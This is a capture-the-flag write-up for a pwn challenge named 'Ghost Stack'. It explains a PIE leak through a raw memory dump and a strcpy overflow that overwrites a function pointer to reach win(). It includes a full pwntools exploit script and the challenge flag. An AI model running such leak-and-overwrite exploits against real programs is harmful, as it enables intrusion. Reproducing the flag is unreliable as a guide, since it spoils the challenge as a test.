@@ -1,0 +1,178 @@
+#################description ###############
+Title  : Ghost Stack
+Category : Pwning
+
+1. BINARY ANALYSIS
+   ---------------
+   
+   The first step is to understand the security mitigations and the file type
+   of the provided binary.
+   
+   Using checksec or the file command:
+   
+   Type:        ELF 64-bit LSB PIE executable (Not stripped)
+   
+   Mitigations:
+      • NX (No-Execute):  Enabled (Cannot execute shellcode on the stack)
+      • Canary:           Enabled (Stack protection is active)
+      • PIE:              Enabled (Base address is randomized)
+
+
+2. PROGRAM WORKFLOW
+   ----------------
+   
+   By interacting with the binary, we determine the following functionality:
+   
+   Authentication:
+      • The program requires a Register and Login step.
+   
+   Dashboard:
+      Once logged in, we have several options:
+      
+      • Read Logs:        On the first execution, this triggers a "raw memory
+                          dump" diagnostic.
+      
+      • Update Password:  Allows the user to change their password.
+      
+      • View Profile:     Displays user details.
+
+
+3. DECOMPILATION
+   -------------
+   
+   Decompiling the binary reveals the use of threads. The main function 
+   creates a worker_thread, passes a buffer to it, and then exits.
+   
+   Key Findings:
+   
+      • Ret2Win:          There is a win() function in the binary that 
+                          provides a shell.
+      
+      • The Structure:    The buffer passed from main contains the username,
+                          password, and a function pointer stored adjacently.
+      
+      • Ghost Mechanic:   The main function exits using pthread_exit, leaving
+                          the worker thread running on the "Ghost Stack" 
+                          (the now-detached stack frame of main).
+   
+   
+   Step 1: Memory Leak (Option 2)
+   -------------------------------
+   
+   Because PIE is enabled, we cannot hardcode the address of the win function.
+   We must use the Read Logs diagnostic to dump up to 256 bytes of raw memory.
+   This leak allows us to calculate the binary's base address.
+   
+   
+   Step 2: Buffer Overflow (Option 3)
+   -----------------------------------
+   
+   The vulnerability exists in the password update logic:
+   
+   C Code:
+      sVar3 = read(0, local_1c8, 0x7f);
+      
+      if (0 < local_228) {
+          local_1c8[local_228 + -1] = '\0';
+      }
+      strcpy(local_220 + 0x20, local_1c8);
+   
+   Since strcpy is a dangerous function that does not check bounds, we can 
+   overflow the password buffer.
+   
+   Exploitation Details:
+      • The Offset:       The password starts at local_220 + 0x20.
+      • The Target:       The function pointer is at local_220 + 0x40.
+      • The Method:       By sending 32 bytes of padding, we fill the password
+                          buffer. Any subsequent bytes will overwrite the
+                          function pointer.
+   
+   
+   Step 3: Execution (Option 4)
+   -----------------------------
+   
+   Selecting View Profile triggers the hijacked function pointer. Instead of
+   running the intended code, the program "stumbles" into our win() function.
+
+
+4. SOLVE SCRIPT
+   ------------
+
+   Python Code:
+   
+      from pwn import *
+
+      # Configuration
+      LEAK_OFFSET_INDEX = 120
+      STATIC_OFFSET_OF_LEAK = 0x186d
+
+      def main():
+          elf = context.binary = ELF('./ghost_stack')
+          
+          p = process('./ghost_stack')
+          
+          # Register
+          p.recvuntil(b">> ")
+          p.sendline(b"1")
+          
+          p.recvuntil(b"Set Username: ")
+          p.sendline(b"admin")
+          
+          p.recvuntil(b"Set Password: ")
+          p.sendline(b"password")
+          
+          # Login
+          p.recvuntil(b">> ")
+          p.sendline(b"2")
+          
+          p.recvuntil(b"Username: ")
+          p.sendline(b"admin")
+          
+          p.recvuntil(b"Password: ")
+          p.sendline(b"password")
+          
+          # Read Logs (Memory Leak)
+          p.recvuntil(b">> ")
+          p.sendline(b"2")
+          
+          p.recvuntil(b"Enter diagnostic buffer size: ")
+          p.sendline(b"128")
+          
+          p.recvuntil(b"--- RAW MEMORY DUMP ---\n")
+          leaked_data = p.recv(128)
+          
+          leaked_ptr = u64(leaked_data[LEAK_OFFSET_INDEX : LEAK_OFFSET_INDEX + 8])
+          log.info(f"Leaked PIE pointer: {hex(leaked_ptr)}")
+          
+          elf.address = leaked_ptr - STATIC_OFFSET_OF_LEAK
+          
+          win_addr = elf.sym['win']
+          
+          log.success(f"Calculated win() address: {hex(win_addr)}")
+          
+          # Craft Payload
+          padding = b"A" * 32
+          payload = padding + p64(win_addr)
+          
+          # Update Password (Buffer Overflow)
+          p.recvuntil(b">> ")
+          p.sendline(b"3")
+          
+          p.recvuntil(b"Enter new password: ")
+          p.sendline(payload)
+          
+          # View Profile (Trigger win())
+          p.recvuntil(b">> ")
+          p.sendline(b"4")
+          
+          p.interactive()
+
+      if __name__ == "__main__":
+          main()
+
+
+================================================================================
+FLAG: KICTF{gh0st_st4ck_d0p_m4st3r}
+================================================================================
+
+
